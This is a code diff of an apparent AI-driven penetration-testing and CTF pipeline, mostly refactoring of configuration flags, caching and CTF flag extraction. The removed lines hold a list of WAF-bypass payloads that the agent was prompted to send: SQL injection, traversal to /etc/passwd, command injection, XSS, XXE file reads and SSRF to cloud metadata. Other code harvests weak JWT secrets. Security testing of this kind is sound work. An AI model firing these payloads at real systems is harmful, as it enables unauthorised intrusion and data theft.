@@ -49,40 +49,33 @@ import urllib.parse
 import uuid
 
 import outputs as _outputs      # noqa: E402
-import payloads as _payloads    # noqa: E402
 import l0_recon as _l0          # noqa: E402
 import contracts                # noqa: E402
 import l2_primitives            # noqa: E402
+import ctf_extract              # noqa: E402
 import deep_verify              # noqa: E402
 import d0_fingerprint           # noqa: E402
 import tactical_skills          # noqa: E402
 import l1_plan                  # noqa: E402
 from l1_plan import ATTACK_TO_KIND, ATTACK_LABELS, resolve_task_provenance  # noqa: E402
 
-SYS_PROMPT = os.path.join(_ROOT, "mvp", "prompts", "system.md")
-CLEAN_SYS_PROMPT = os.path.join(_ROOT, "mvp", "prompts", "system-l2.md")
+SYS_PROMPT = os.path.join(_ROOT, "mvp", "prompts", "system-l2.md")
+CLEAN_SYS_PROMPT = SYS_PROMPT
 PREFLIGHT_BLOCKERS = checks.PREFLIGHT_BLOCKERS
 DEFAULT_ROUNDS = int(os.environ.get("FX_L2_ROUNDS", "2"))
-L2_REPORT_MODE = os.environ.get("FX_L2_REPORT_MODE", "l2_minimal")
+L2_REPORT_MODE = "l2_minimal"
 
 
 def _resolve_l2_sys_prompt() -> str:
-    """解析流水线 L2 系统提示词：默认加载精简去幽灵化 system-l2.md，FX_L2_CLEAN_SYSPROMPT=0 一键回退 system.md。"""
-    if os.environ.get("FX_L2_CLEAN_SYSPROMPT", "1").strip() != "0" and os.path.isfile(CLEAN_SYS_PROMPT):
-        return CLEAN_SYS_PROMPT
+    """返回流水线 L2 系统提示词路径（system-l2.md）。"""
     return SYS_PROMPT
-
-
-def _l2_legacy_sidecars_enabled() -> bool:
-    """控制流水线 L2 是否启用单兵 MVP 跨作业旁路（engagement.db / memory_brief / run_state / goals.decompose）。"""
-    return os.environ.get("FX_L2_LEGACY_SIDECARS", "0").strip() == "1"
 
 
 def _emit_t2_enabled():
     """T2 finding 发布开关（默认开启；关闭只抑制发布，attempt 仍记录 T2）。"""
     return os.environ.get("FX_ASSERT_EMIT_T2", "1") != "0"
 
-# L2 恒定精简工具白名单（不按 attack 增删以保持前缀缓存一致）；FX_L2_TOOLS_FULL=1 退回全量。
+# L2 恒定精简工具白名单（不按 attack 增删以保持前缀缓存一致）。
 L2_TOOL_ALLOWLIST = [
     "http_request",
     "run_js_scan",
@@ -105,9 +98,7 @@ L2_FOCUS_TOOL_ALLOWLIST = [*L2_TOOL_ALLOWLIST, "run_verify_script"]
 
 
 def _l2_tool_allowlist():
-    """Return the constant L2 tool allowlist, or None when FX_L2_TOOLS_FULL=1."""
-    if os.environ.get("FX_L2_TOOLS_FULL") == "1":
-        return None
+    """Return a copy of the constant L2 tool allowlist."""
     return list(L2_TOOL_ALLOWLIST)
 
 
@@ -178,7 +169,7 @@ _REWARM_STATE = {"count": 0}
 def _round1_cache_missed(log_path, min_prompt_n=None):
     """若任务日志首条 round=1 的 model_timings 显示 cache_n==0 且 prompt 足够长，返回 True。"""
     if min_prompt_n is None:
-        min_prompt_n = 1024 if _resolve_l2_sys_prompt() == CLEAN_SYS_PROMPT else _REWARM_MIN_PROMPT_N
+        min_prompt_n = 1024
     if not log_path or not os.path.isfile(log_path):
         return False
     try:
@@ -357,12 +348,12 @@ def _attach_attempt_audit(attempt, ev_ref="", ev_refs=None, log_path="", audit_l
     clean_refs = [r for r in (ev_refs or []) if isinstance(r, str) and r]
     if ev_ref:
         attempt["evidence_ref"] = ev_ref
-        if str(ev_ref).startswith("log:"):
+        if state.parse_evidence_ref(ev_ref) is not None:
             attempt["audit_ref"] = ev_ref
     if clean_refs:
         attempt["evidence_refs"] = list(dict.fromkeys(clean_refs))
-        if not str(attempt.get("evidence_ref") or "").startswith("log:"):
-            first_log = next((r for r in attempt["evidence_refs"] if str(r).startswith("log:")), "")
+        if state.parse_evidence_ref(attempt.get("evidence_ref")) is None:
+            first_log = next((r for r in attempt["evidence_refs"] if state.parse_evidence_ref(r) is not None), "")
             if first_log:
                 attempt["evidence_ref"] = first_log
                 attempt["audit_ref"] = first_log
@@ -1920,72 +1911,7 @@ GOAL_TMPL = (
     "{avail}"
 )
 
-# 主动推送阶梯与必发变体到 goal，避免依赖模型被动调用拉式知识库工具。
-LADDER_MAX = int(os.environ.get("FX_L2_LADDER_MAX", "8"))
 KNOWN_MAX = int(os.environ.get("FX_L2_KNOWN_MAX", "6"))
-
-_MUST_SEND = {
-    "sqli": [
-        "大小写混合的 OR：`' OR '1'='1` 用大写 OR（WAF 签名大小写敏感）",
-        "大写 UNION：`' UNION SELECT 1,2,3--` （同上）",
-        "类型转换：`1 AND CAST('x' AS INT)`",
-        "时间盲：`1' AND SLEEP(5)--` 与 `1; WAITFOR DELAY '0:0:5'--`",
-    ],
-    "path_traversal": [
-        "双编码：`..%252f..%252f..%252fetc%252fpasswd`（WAF 只解一层）",
-        "过长的 UTF-8：`..%c0%af..%c0%afetc/passwd`",
-        "混合分隔符：`..\\/..\\/..\\/etc/passwd`",
-        "参数路径形式：把 payload 放进路径段而不是查询参数",
-    ],
-    "cmdi": [
-        "管道符：`127.0.0.1 | id`（WAF 挡 ; 和 &&，但常漏 |）",
-        "换行：`127.0.0.1%0aid`",
-        "子 shell：`127.0.0.1 $(id)` 与反引号形式",
-        "空格替代：`127.0.0.1${IFS}id`",
-    ],
-    "xss": [
-        "非 script 标签：`<img src=x onerror=alert(1)>`（WAF 常只拦 <script>）",
-        "事件属性：`<svg onload=alert(1)>`、`<body onpageshow=alert(1)>`",
-        "编码：`<img src=x onerror=&#97;lert(1)>`",
-        "大小写：`<ScRiPt>alert(1)</ScRiPt>`",
-    ],
-    "ssti": [
-        "**先核对常见模板参数名**（tpl/template/text/content/body/message/name）—— 不同的实现读不同的字段",
-        "覆盖主流模板引擎算术探针：分别独立试 `{{7*7}}` / `{{7*'7'}}`（Jinja2/Twig）、`${7*7}`（FreeMarker/EL）、`<%= 7*7 %>`（ERB/EJS），每次请求只放单一引擎语法以便归因",
-    ],
-    "xxe": [
-        "参数名试 xml / data / body / payload 四种"
-        "（不同实现读不同字段，字段错会静默返回空）",
-        '实体读文件：`<!DOCTYPE r [<!ENTITY x SYSTEM "file:///etc/passwd">]><r>&x;</r>`',
-        '参数实体：`<!DOCTYPE r [<!ENTITY % p SYSTEM "file:///etc/passwd">%p;]><r/>`',
-    ],
-    "ssrf": [
-        "十进制 IP：`http://2130706433/`（127.0.0.1 的另一种写法）",
-        "十六进制：`http://0x7f000001/`",
-        "userinfo 绕过：`http://expected.com@127.0.0.1/`",
-        "云元数据：`http://169.254.169.254/latest/meta-data/`",
-    ],
-    "cors": [
-        "构造 `Origin: https://evil.example` 看响应里 Access-Control-Allow-Origin 是否原样回显",
-        "同时测 `Origin: null`",
-        "带 `OPTIONS` 预检看 Access-Control-Allow-Credentials",
-    ],
-}
-
-
-def _must_send_block(attack):
-    """把"必发变体"渲染成一段指令。没有对应条目就返回空串。"""
-    items = _MUST_SEND.get(str(attack))
-    if not items:
-        return ""
-    lines = ["", "【下面每一条都要试，但**每个候选单独发一次请求**】"]
-    for i, it in enumerate(items, 1):
-        lines.append("  %d. %s" % (i, it))
-    lines.append("  注意：不要把多个候选合并进同一个请求体 —— 那样被拦时"
-                 "无法判断是哪个触发的，而且更容易整体被规则命中。")
-    lines.append("  说明：只试其中一两个，是同一套代码在不同轮次结果不一样的"
-                 "主要原因。")
-    return "\n".join(lines) + "\n"
 
 
 _IDENTITY_SUMMARY_CLAIMS = (
@@ -2069,8 +1995,6 @@ def _render_request_contract_block(task):
 
 def _public_reset_account_hint(endpoint) -> str:
     """为密码重置任务提取同源非派生的公开测试账户名/邮箱标识（严禁包含任何口令、令牌或会话凭据）。"""
-    if os.environ.get("FX_RESET_PUBLIC_ACCT_HINT", "1").strip() == "0":
-        return ""
     if not isinstance(_AUTH_CONTEXT, dict):
         return ""
     ep_origin = contracts.url_origin(str(endpoint or ""))
@@ -2177,7 +2101,140 @@ def _brief_collect_l0_logs(rundir: str) -> list[str]:
     return paths[:2]
 
 
-def _render_blackbox_context_brief(rundir, task, *, max_chars: int = 900) -> str:
+_L0_BRIEF_INDEX_LOCK = threading.Lock()
+_L0_BRIEF_INDEX_CACHE: dict[str, tuple[tuple, dict]] = {}
+
+
+def _get_l0_brief_index(rundir: str) -> dict:
+    """按 L0 产物与日志文件 mtime 索引同源路径摘要，避免每个 L2 任务重复全量扫描 logs/l0*.jsonl。"""
+    l0_ep_file = os.path.join(rundir, state.FILES["l0"])
+    hdr_file = os.path.join(rundir, "l0_headers.json")
+    log_paths = _brief_collect_l0_logs(rundir)
+    sig_parts = []
+    for p in (l0_ep_file, hdr_file, *log_paths):
+        try:
+            st = os.stat(p)
+            sig_parts.append((p, st.st_mtime_ns, st.st_size))
+        except OSError:
+            sig_parts.append((p, 0, 0))
+    sig = tuple(sig_parts)
+    with _L0_BRIEF_INDEX_LOCK:
+        hit = _L0_BRIEF_INDEX_CACHE.get(rundir)
+        if hit is not None and hit[0] == sig:
+            return hit[1]
+
+    raw_eps = None
+    try:
+        raw_eps = state.read(rundir, "l0")
+    except Exception:                                             # noqa: BLE001
+        raw_eps = None
+    ep_list = [e for e in raw_eps if isinstance(e, dict)] if isinstance(raw_eps, list) else []
+    eps_by_key: dict[tuple[str, str], list[dict]] = {}
+    for ep in ep_list:
+        u = str(ep.get("url") or "").strip()
+        if not u:
+            continue
+        orig = contracts.url_origin(u) or ""
+        ep_p = contracts.url_path(u).rstrip("/") or "/"
+        eps_by_key.setdefault((orig, ep_p), []).append(ep)
+
+    obs_by_key: dict[tuple[str, str], dict] = {}
+    for log_p in log_paths:
+        try:
+            records = state.read_jsonl_with_lineno(log_p)
+        except Exception:                                         # noqa: BLE001
+            continue
+        for _ln, rec in records:
+            if not isinstance(rec, dict):
+                continue
+            if rec.get("event") != "tool_call" or rec.get("tool") != "http_request":
+                continue
+            rec_url = str(rec.get("url") or "").strip()
+            if not rec_url:
+                continue
+            rec_orig = contracts.url_origin(rec_url) or ""
+            rec_path = contracts.url_path(rec_url).rstrip("/") or "/"
+            bucket = obs_by_key.setdefault(
+                (rec_orig, rec_path),
+                {"page_text": "", "page_comments": "", "custom_hdrs": [], "cookie_names": []},
+            )
+            rh_raw = rec.get("result_head")
+            rh = {}
+            if isinstance(rh_raw, dict):
+                rh = rh_raw
+            elif isinstance(rh_raw, str) and rh_raw.strip().startswith("{"):
+                try:
+                    parsed_rh = json.loads(rh_raw)
+                    if isinstance(parsed_rh, dict):
+                        rh = parsed_rh
+                except ValueError:
+                    rh = {}
+            ct = str(rh.get("content_type") or "").split(";")[0].strip().lower()
+            ev_body = rec.get("evidence_body") if isinstance(rec.get("evidence_body"), str) else ""
+            if not ev_body and isinstance(rh.get("body_head"), str):
+                ev_body = rh["body_head"]
+            if not bucket["page_text"] and ev_body and ("html" in ct or ev_body.lstrip().startswith("<")):
+                bucket["page_text"] = _brief_strip_html_visible(ev_body, max_chars=240)
+            if not bucket["page_comments"] and ev_body:
+                bucket["page_comments"] = _brief_extract_comments(ev_body, max_chars=160)
+            resp_h = rec.get("resp_headers") if isinstance(rec.get("resp_headers"), dict) else {}
+            for hk, hv in resp_h.items():
+                if not isinstance(hk, str):
+                    continue
+                hkl = hk.strip().lower()
+                if hkl == "set-cookie" and isinstance(hv, str):
+                    first_part = hv.split(";", 1)[0]
+                    if "=" in first_part:
+                        cname = first_part.split("=", 1)[0].strip()
+                        if cname and cname not in bucket["cookie_names"] and len(bucket["cookie_names"]) < 6:
+                            bucket["cookie_names"].append(cname)
+                elif hkl and hkl not in _BRIEF_BOILERPLATE_HEADERS and len(bucket["custom_hdrs"]) < 4:
+                    if _BRIEF_SENSITIVE_HEADER_RE.search(hkl):
+                        item_h = f"{hk.strip()}=<redacted>"
+                    else:
+                        safe_hv = _brief_redact(str(hv or "").strip())[:40]
+                        item_h = f"{hk.strip()}={safe_hv}" if safe_hv else hk.strip()
+                    if item_h not in bucket["custom_hdrs"]:
+                        bucket["custom_hdrs"].append(item_h)
+
+    hdr_base_origin = ""
+    hdr_cookies: list[str] = []
+    try:
+        if os.path.isfile(hdr_file):
+            with open(hdr_file, encoding="utf-8") as fh:
+                hdr_obj = json.load(fh)
+            if isinstance(hdr_obj, dict):
+                hdr_base_origin = contracts.url_origin(str(hdr_obj.get("base") or "")) or ""
+                for ptr in (hdr_obj.get("set_cookie_pointers") or ()):
+                    if not isinstance(ptr, dict):
+                        continue
+                    ptr_names = []
+                    if isinstance(ptr.get("cookie_names"), list):
+                        ptr_names.extend(ptr["cookie_names"])
+                    for sk in ("cookie_name", "name"):
+                        if ptr.get(sk):
+                            ptr_names.append(ptr[sk])
+                    for raw_cn in ptr_names:
+                        cn = str(raw_cn or "").strip()
+                        if cn and cn not in hdr_cookies and len(hdr_cookies) < 6:
+                            hdr_cookies.append(cn)
+    except (OSError, ValueError, TypeError):
+        pass
+
+    idx_obj = {
+        "eps_by_key": eps_by_key,
+        "obs_by_key": obs_by_key,
+        "hdr_base_origin": hdr_base_origin,
+        "hdr_cookies": hdr_cookies,
+    }
+    with _L0_BRIEF_INDEX_LOCK:
+        if len(_L0_BRIEF_INDEX_CACHE) >= 8:
+            _L0_BRIEF_INDEX_CACHE.clear()
+        _L0_BRIEF_INDEX_CACHE[rundir] = (sig, idx_obj)
+    return idx_obj
+
+
+def _render_blackbox_context_brief(rundir, task, *, max_chars: int = 900, wm_entry: dict | None = None) -> str:
     """从 L0/工作记忆既有落盘产物提炼与当前任务同源的紧凑黑盒现场简报（脱敏且 <=max_chars）。"""
     if not l2_context_brief_enabled():
         return ""
@@ -2193,26 +2250,18 @@ def _render_blackbox_context_brief(rundir, task, *, max_chars: int = 900) -> str
     except (TypeError, ValueError):
         cap = 900
 
-    # 1. 读取 l0_endpoints.json，定位同源同路径或表单页关联端点
-    raw_eps = None
-    try:
-        raw_eps = state.read(rundir, "l0")
-    except Exception:                                             # noqa: BLE001
-        raw_eps = None
-    ep_list = [e for e in raw_eps if isinstance(e, dict)] if isinstance(raw_eps, list) else []
-
-    matched_eps: list[dict] = []
+    idx = _get_l0_brief_index(rundir)
+    orig_key = task_origin or ""
+    matched_eps: list[dict] = list(idx["eps_by_key"].get((orig_key, task_path), ()))
+    if not task_origin:
+        for (ok, pk), rows in idx["eps_by_key"].items():
+            if ok and pk == task_path:
+                matched_eps.extend(rows)
     form_pages: set[str] = set()
-    for ep in ep_list:
-        u = str(ep.get("url") or "").strip()
-        if not u or (task_origin and contracts.url_origin(u) != task_origin):
-            continue
-        ep_p = contracts.url_path(u).rstrip("/") or "/"
-        if ep_p == task_path:
-            matched_eps.append(ep)
-            fp = ep.get("form_page")
-            if isinstance(fp, str) and fp and contracts.url_origin(fp) == task_origin:
-                form_pages.add(contracts.url_path(fp).rstrip("/") or "/")
+    for ep in matched_eps:
+        fp = ep.get("form_page")
+        if isinstance(fp, str) and fp and contracts.url_origin(fp) == task_origin:
+            form_pages.add(contracts.url_path(fp).rstrip("/") or "/")
 
     rc = task.get("request_contract") if isinstance(task.get("request_contract"), dict) else {}
     form_defaults: dict[str, str] = {}
@@ -2259,92 +2308,34 @@ def _render_blackbox_context_brief(rundir, task, *, max_chars: int = 900) -> str
     if form_parts:
         sections.append("  · " + "；".join(form_parts))
 
-    # 2. 扫描同源目标端点与关联表单页的 L0 日志记录，提取首屏可见提示、注释、自定义响应头与 Cookie 名
-    target_paths = {task_path} | form_pages
+    # 2. 按已缓存同源路径摘要聚合首屏可见提示、注释、自定义响应头与 Cookie 名
+    target_paths = [task_path, *(p for p in sorted(form_pages) if p != task_path)]
     page_text = ""
     page_comments = ""
     custom_hdrs: list[str] = []
     cookie_names: list[str] = []
+    for tp in target_paths:
+        buckets = [idx["obs_by_key"].get((orig_key, tp))]
+        if not task_origin:
+            buckets.extend(v for (ok, pk), v in idx["obs_by_key"].items() if ok and pk == tp)
+        for b in buckets:
+            if not isinstance(b, dict):
+                continue
+            if not page_text and b["page_text"]:
+                page_text = b["page_text"]
+            if not page_comments and b["page_comments"]:
+                page_comments = b["page_comments"]
+            for ch in b["custom_hdrs"]:
+                if ch not in custom_hdrs and len(custom_hdrs) < 4:
+                    custom_hdrs.append(ch)
+            for cn in b["cookie_names"]:
+                if cn not in cookie_names and len(cookie_names) < 6:
+                    cookie_names.append(cn)
 
-    for log_p in _brief_collect_l0_logs(rundir):
-        try:
-            records = state.read_jsonl_with_lineno(log_p)
-        except Exception:                                         # noqa: BLE001
-            continue
-        for _ln, rec in records:
-            if not isinstance(rec, dict):
-                continue
-            if rec.get("event") != "tool_call" or rec.get("tool") != "http_request":
-                continue
-            rec_url = str(rec.get("url") or "").strip()
-            if not rec_url or (task_origin and contracts.url_origin(rec_url) != task_origin):
-                continue
-            rec_path = contracts.url_path(rec_url).rstrip("/") or "/"
-            if rec_path not in target_paths:
-                continue
-            rh_raw = rec.get("result_head")
-            rh = {}
-            if isinstance(rh_raw, dict):
-                rh = rh_raw
-            elif isinstance(rh_raw, str) and rh_raw.strip().startswith("{"):
-                try:
-                    parsed_rh = json.loads(rh_raw)
-                    if isinstance(parsed_rh, dict):
-                        rh = parsed_rh
-                except ValueError:
-                    rh = {}
-            ct = str(rh.get("content_type") or "").split(";")[0].strip().lower()
-            ev_body = rec.get("evidence_body") if isinstance(rec.get("evidence_body"), str) else ""
-            if not ev_body and isinstance(rh.get("body_head"), str):
-                ev_body = rh["body_head"]
-
-            if not page_text and ev_body and ("html" in ct or ev_body.lstrip().startswith("<")):
-                page_text = _brief_strip_html_visible(ev_body, max_chars=240)
-            if not page_comments and ev_body:
-                page_comments = _brief_extract_comments(ev_body, max_chars=160)
-            resp_h = rec.get("resp_headers") if isinstance(rec.get("resp_headers"), dict) else {}
-            for hk, hv in resp_h.items():
-                if not isinstance(hk, str):
-                    continue
-                hkl = hk.strip().lower()
-                if hkl == "set-cookie" and isinstance(hv, str):
-                    first_part = hv.split(";", 1)[0]
-                    if "=" in first_part:
-                        cname = first_part.split("=", 1)[0].strip()
-                        if cname and cname not in cookie_names and len(cookie_names) < 6:
-                            cookie_names.append(cname)
-                elif hkl and hkl not in _BRIEF_BOILERPLATE_HEADERS and len(custom_hdrs) < 4:
-                    if _BRIEF_SENSITIVE_HEADER_RE.search(hkl):
-                        item_h = f"{hk.strip()}=<redacted>"
-                    else:
-                        safe_hv = _brief_redact(str(hv or "").strip())[:40]
-                        item_h = f"{hk.strip()}={safe_hv}" if safe_hv else hk.strip()
-                    if item_h not in custom_hdrs:
-                        custom_hdrs.append(item_h)
-
-    # 补充 l0_headers.json 的 Set-Cookie 键名（仅名称，不含原值）
-    try:
-        hdr_file = os.path.join(rundir, "l0_headers.json")
-        if os.path.isfile(hdr_file):
-            hdr_obj = json.load(open(hdr_file, encoding="utf-8"))
-            if isinstance(hdr_obj, dict):
-                hdr_base = str(hdr_obj.get("base") or "")
-                if not hdr_base or not task_origin or contracts.url_origin(hdr_base) == task_origin:
-                    for ptr in (hdr_obj.get("set_cookie_pointers") or ()):
-                        if not isinstance(ptr, dict):
-                            continue
-                        ptr_names = []
-                        if isinstance(ptr.get("cookie_names"), list):
-                            ptr_names.extend(ptr["cookie_names"])
-                        for sk in ("cookie_name", "name"):
-                            if ptr.get(sk):
-                                ptr_names.append(ptr[sk])
-                        for raw_cn in ptr_names:
-                            cn = str(raw_cn or "").strip()
-                            if cn and cn not in cookie_names and len(cookie_names) < 6:
-                                cookie_names.append(cn)
-    except Exception:                                             # noqa: BLE001
-        pass
+    if not idx["hdr_base_origin"] or not task_origin or idx["hdr_base_origin"] == task_origin:
+        for cn in idx["hdr_cookies"]:
+            if cn not in cookie_names and len(cookie_names) < 6:
+                cookie_names.append(cn)
 
     # 节 2：页面可见提示、注释与响应头/Cookie 键名
     if page_text:
@@ -2359,11 +2350,12 @@ def _render_blackbox_context_brief(rundir, task, *, max_chars: int = 900) -> str
     if hdr_bits:
         sections.append("  · 响应头/会话线索：" + "；".join(hdr_bits))
 
-    # 节 3：工作记忆前置诊断摘要（仅在存在有效诊断条目时补充）
-    try:
-        wm_entry = state.get_task_working_memory(rundir, state.root_task_id_of(task))
-    except Exception:                                             # noqa: BLE001
-        wm_entry = None
+    # 节 3：工作记忆前置诊断摘要（优先复用调用方已取出的 wm_entry，避免二次读取）
+    if wm_entry is None:
+        try:
+            wm_entry = state.get_task_working_memory(rundir, state.root_task_id_of(task))
+        except Exception:                                         # noqa: BLE001
+            wm_entry = None
     if isinstance(wm_entry, dict):
         diag_bits: list[str] = []
         fchars = [str(c) for c in (wm_entry.get("filtered_chars") or ()) if isinstance(c, str) and c]
@@ -2465,28 +2457,21 @@ def _make_goal(
             except Exception:                                     # noqa: BLE001
                 bb_entry = None
 
-    card_text = ""
-    if tactical_skills.tactical_skills_enabled():
-        try:
-            card_text = tactical_skills.render_tactical_card(
-                task,
-                bb_entry,
-                working_memory=wm_entry,
-                profile=eff_prof,
-                allow_verify_script=bool(allow_verify_script),
-            )
-        except Exception:                                         # noqa: BLE001
-            card_text = ""
+    try:
+        card_text = tactical_skills.render_tactical_card(
+            task,
+            bb_entry,
+            working_memory=wm_entry,
+            profile=eff_prof,
+            allow_verify_script=bool(allow_verify_script),
+        )
+    except Exception:                                             # noqa: BLE001
+        card_text = ""
 
     if card_text:
         ladder = "\n\n【战术状态卡（按现场画像与判据推进）】\n" + card_text + "\n"
     else:
-        ladder_text = _payloads.render(attack, endpoint, max_items=LADDER_MAX)
-        if ladder_text:
-            ladder = ("\n\n【该试什么：按下面这个阶梯来，不用自己想】\n"
-                      + ladder_text + "\n")
-        else:
-            ladder = ""
+        ladder = ""
 
     # 透传前序已确认发现，维持跨任务链式推理上下文。
     known = ""
@@ -2511,7 +2496,6 @@ def _make_goal(
             pass
 
     # 注入前序工作项已提取的结构化输出值与缺参提示
-    must = _must_send_block(task.get("attack"))
     need = task.get("need_params") or []
     param_hint = ""
     if need:
@@ -2546,7 +2530,7 @@ def _make_goal(
     context_brief = ""
     if rundir and l2_context_brief_enabled():
         try:
-            context_brief = _render_blackbox_context_brief(rundir, task)
+            context_brief = _render_blackbox_context_brief(rundir, task, wm_entry=wm_entry)
         except Exception:                                         # noqa: BLE001
             context_brief = ""
 
@@ -2554,7 +2538,7 @@ def _make_goal(
                             label=ATTACK_LABELS.get(attack, attack), attack=attack,
                             auth_note=auth_note,
                             ladder=ladder, known=known, escalation=esc,
-                            avail=contract_block + context_brief + controls_block + must + param_hint + avail)
+                            avail=contract_block + context_brief + controls_block + param_hint + avail)
 
 
 _FAIL_REASON_BUCKETS = (
@@ -2679,10 +2663,18 @@ def _harness_attempt(task, method, url, request_body, status, body,
         "assert_state": st,
         "primary_failure": pf,
         "counts_as_target_check": is_target,
-        "evidence_ref": "harness:%s" % (source or task.get("attack")),
+        "evidence_ref": (
+            str(source)
+            if isinstance(source, str) and source.startswith("harness:")
+            else "harness:%s" % (source or task.get("attack"))
+        ),
         "log_path": "",
         "outputs": outputs or {},
-        "source": "harness:%s" % (source or task.get("attack")),
+        "source": (
+            str(source)
+            if isinstance(source, str) and source.startswith("harness:")
+            else "harness:%s" % (source or task.get("attack"))
+        ),
     }
 
 
@@ -4477,63 +4469,8 @@ def _state_gate_skip(task, code, why, identity):
     return l2_primitives._project_assert_fields(attempt)
 
 
-def _extract_verify_script_ctf_flag(rec, *, profile: str = "blackbox", flag_regex=None):
-    """从 run_verify_script 工具审计记录中提取非自回显且未被沙箱拦截的 CTF 旗帜与引用列表。"""
-    if str(profile or "").strip().lower() != "ctf" or not isinstance(rec, dict):
-        return None, []
-    rh_raw = rec.get("result_head")
-    rh_obj = {}
-    if isinstance(rh_raw, str) and rh_raw.strip():
-        try:
-            parsed = json.loads(rh_raw)
-            if isinstance(parsed, dict):
-                rh_obj = parsed
-        except ValueError:
-            rh_obj = {}
-    if rh_obj.get("blocked") is True:
-        return None, []
-    refs = [str(r) for r in (rh_obj.get("evidence_refs") or ()) if isinstance(r, str) and r.strip()]
-    args_raw = rec.get("args")
-    candidates = []
-    if isinstance(rh_obj.get("ctf_flag_value"), str) and rh_obj["ctf_flag_value"].strip():
-        candidates.append(rh_obj["ctf_flag_value"].strip())
-    for blob in (rec.get("evidence_body"), rh_obj.get("stdout"), rh_raw):
-        if isinstance(blob, str) and blob:
-            candidates.append(blob)
-    for blob in candidates:
-        hit = evidence_assert.detect_ctf_flag(blob, profile="ctf", flag_regex=flag_regex)
-        if hit and not evidence_assert._request_echoes_ctf_flag(hit, request_args=args_raw):
-            return hit, refs
-    return None, refs
-
-
-def _log_contains_ctf_flag(log_path, *, profile: str = "blackbox", flag_regex=None) -> bool:
-    """检查当前作业审计日志中是否已出现命中的 CTF 旗帜。"""
-    if str(profile or "").strip().lower() != "ctf":
-        return False
-    if not log_path or not os.path.isfile(log_path):
-        return False
-    try:
-        with open(log_path, encoding="utf-8", errors="replace") as fh:
-            for raw in fh:
-                line = raw.strip()
-                if not line:
-                    continue
-                try:
-                    rec = json.loads(line)
-                except ValueError:
-                    continue
-                if not isinstance(rec, dict):
-                    continue
-                for fld in ("evidence_body", "result_head", "stdout"):
-                    val = rec.get(fld)
-                    if isinstance(val, str) and val and evidence_assert.detect_ctf_flag(
-                        val, profile="ctf", flag_regex=flag_regex,
-                    ):
-                        return True
-    except OSError:
-        return False
-    return False
+_extract_verify_script_ctf_flag = ctf_extract.extract_verify_script_ctf_flag
+_log_contains_ctf_flag = ctf_extract.log_contains_ctf_flag
 
 
 def _sync_working_memory_after_task(
@@ -4803,7 +4740,7 @@ def _run_identity_task(rundir, task, rounds, known_findings=None, available_valu
     _allow_vs = bool(
         _is_focus and _codeexec.verify_script_enabled(explicit_allow=(task.get("allow_verify_script") is True))
     )
-    if _allow_vs and os.environ.get("FX_L2_TOOLS_FULL") != "1":
+    if _allow_vs:
         tool_allowlist = list(L2_FOCUS_TOOL_ALLOWLIST)
     else:
         tool_allowlist = _l2_tool_allowlist()
@@ -4893,7 +4830,6 @@ def _run_identity_task(rundir, task, rounds, known_findings=None, available_valu
             return False
     else:
         _brake_fn = None
-    control_gate_on = os.environ.get("FX_L2_CONTROL_GATE", "1") != "0"
 
     _prev_task_method = getattr(_TASK_LOCAL, "task_method", None)
     previous_task = getattr(_TASK_LOCAL, "write_gate_task", None)
@@ -4924,10 +4860,9 @@ def _run_identity_task(rundir, task, rounds, known_findings=None, available_valu
                 report_mode=report_mode,
                 should_report_fn=should_report,
                 keep_system_static=_l2_static_sys(),
-                completion_gate_fn=(_completion_gate if control_gate_on else None),
+                completion_gate_fn=_completion_gate,
                 post_tool_hook=stop_tracker.on_tool_result,
                 round_brake_fn=_brake_fn,
-                enable_legacy_sidecars=_l2_legacy_sidecars_enabled(),
             )
             if scope_ports:
                 job_kw["scope_ports"] = scope_ports
@@ -4967,7 +4902,7 @@ def _run_identity_task(rundir, task, rounds, known_findings=None, available_valu
     finally:
         _TASK_LOCAL.task_method = _prev_task_method
         _TASK_LOCAL.write_gate_task = previous_task
-    if control_gate_on and control_tracker.control_ids:
+    if control_tracker.control_ids:
         control_tracker.evaluate_controls(
             log_path,
             has_external_readback=stop_tracker.has_readback_evidence,
@@ -5414,7 +5349,7 @@ def _run_identity_task(rundir, task, rounds, known_findings=None, available_valu
                     task["_harvested_derived_count"] = _after_da - _before_da
         except Exception:                                         # noqa: BLE001
             pass
-    if rundir and log_path and derived_full_consume_enabled():
+    if rundir and log_path:
         try:
             _jwt_origin = contracts.url_origin(str(task.get("endpoint") or ""))
             if _jwt_origin:
@@ -6506,14 +6441,9 @@ def _derived_probe_accepts(url, headers, *, request_fn=None, timeout=8, baseline
     return resp, base
 
 
-def derived_full_consume_enabled() -> bool:
-    """回滚开关：是否启用 derived_artifacts 全载体消费与 check_jwt 弱密钥桥接（FX_DERIVED_FULL_CONSUME=0 回退旧路径）。"""
-    return os.environ.get("FX_DERIVED_FULL_CONSUME", "1").strip() != "0"
-
-
 def _harvest_check_jwt_weak_secrets(rundir, log_path, target_origin, *, source_task_id: str = "") -> int:
     """扫描单任务审计日志中 check_jwt 离线爆破命中的非空 weak_secret，同源登记为 jwt_secret 派生材料。"""
-    if not derived_full_consume_enabled() or not rundir or not isinstance(log_path, str) or not log_path:
+    if not rundir or not isinstance(log_path, str) or not log_path:
         return 0
     if not os.path.isfile(log_path):
         return 0
@@ -6922,7 +6852,7 @@ def _auto_verify_derived_artifacts(rundir, target_origin, *, tasks=None,
 
     安全边界：严格同源、共享有界探测上限、每次独立请求（不继承任务会话且禁跨源重定向）、
     仅 401/403 基线被 2xx 非登录页逆转（或负向对照确认登录签发有效会话）时才登记身份；
-    单条材料异常只隔离跳过并留脱敏审计；FX_DERIVED_FULL_CONSUME=0 一键回退原 Bearer 路径。
+    单条材料异常只隔离跳过并留脱敏审计。
     """
     summary = {"enabled": True, "probed": 0, "registered_ids": [],
                "skipped": [], "errors": []}
@@ -6955,191 +6885,6 @@ def _auto_verify_derived_artifacts(rundir, target_origin, *, tasks=None,
                 eff_tasks = loaded_l1
         except Exception:                                         # noqa: BLE001
             eff_tasks = None
-
-    full_consume = derived_full_consume_enabled()
-    if not full_consume:
-        jwt_secrets = [a for a in artifacts if str(a.get("kind") or "").lower() == "jwt_secret"]
-        bearer_tokens = [a for a in artifacts if str(a.get("kind") or "").lower() == "bearer_jwt"]
-        unsupported = [a for a in artifacts
-                       if str(a.get("kind") or "").lower() not in ("jwt_secret", "bearer_jwt")]
-        if not jwt_secrets and not bearer_tokens:
-            summary["skipped"].append("no_verifiable_artifact_kind")
-            return summary
-
-        urls = _derived_probe_urls(rundir, origin, eff_tasks, limit=max(1, int(max_probes or 3)))
-        if not urls:
-            summary["skipped"].append("no_probe_endpoint")
-            return summary
-
-        ckpt = state.read(rundir, "checkpoint")
